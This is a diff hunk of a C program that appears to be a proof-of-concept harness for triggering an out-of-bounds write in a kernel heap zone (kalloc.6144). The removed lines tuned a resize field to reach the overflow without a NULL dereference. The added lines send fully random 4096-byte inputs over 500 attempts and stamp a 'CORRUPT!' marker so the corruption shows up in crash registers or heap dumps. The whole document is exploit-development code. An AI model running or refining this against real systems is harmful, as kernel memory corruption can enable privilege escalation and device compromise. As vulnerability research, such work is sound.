@@ -157,24 +157,17 @@ int main(int argc, char **argv) {
     uint8_t input[4096];
     uint8_t output[4096];
 
-    /* Resize values that target kalloc.6144 OOB without NULL deref.
-     * Avoid huge values (→ NULL) and zero (→ no alloc).
-     * Values 0x1000-0x6000 produce allocations in the 4K-24K range. */
-    uint32_t resize_vals[] = {0x1800, 0x2000, 0x3000, 0x4000, 0x5000, 0x5F00};
-    int nresize = sizeof(resize_vals) / sizeof(resize_vals[0]);
+    /* Fully random input — the OOB only triggers when random values
+     * pass all validation checks. We mark the last 512 bytes with
+     * our "CORRUPT!" pattern so it's identifiable in crash registers
+     * or heap dumps, while leaving the control fields random. */
 
-    for (int attempt = 0; attempt < 200; attempt++) {
-        memset(input, 0, sizeof(input));
+    for (int attempt = 0; attempt < 500; attempt++) {
+        /* Fully random — this is what triggers the OOB */
+        arc4random_buf(input, sizeof(input));
 
-        /* Controlled prefix — randomize fields EXCEPT offset 0x7C (resize).
-         * Keep resize moderate to avoid NULL deref path. */
-        arc4random_buf(input, 0x7C);
-        *(uint32_t *)(input + 0x7C) = resize_vals[attempt % nresize];
-        /* 0x80-0x83: small controlled value */
-        *(uint32_t *)(input + 0x80) = 0x00000100;
-
-        /* Fill data region (0x84+) with "CORRUPT!" pattern */
-        for (int j = 0x84; j < 4096 - 7; j += 8) {
+        /* Stamp last 512 bytes with identifiable pattern */
+        for (int j = 4096 - 512; j < 4096 - 7; j += 8) {
             memcpy(input + j, "CORRUPT!", 8);
         }
 
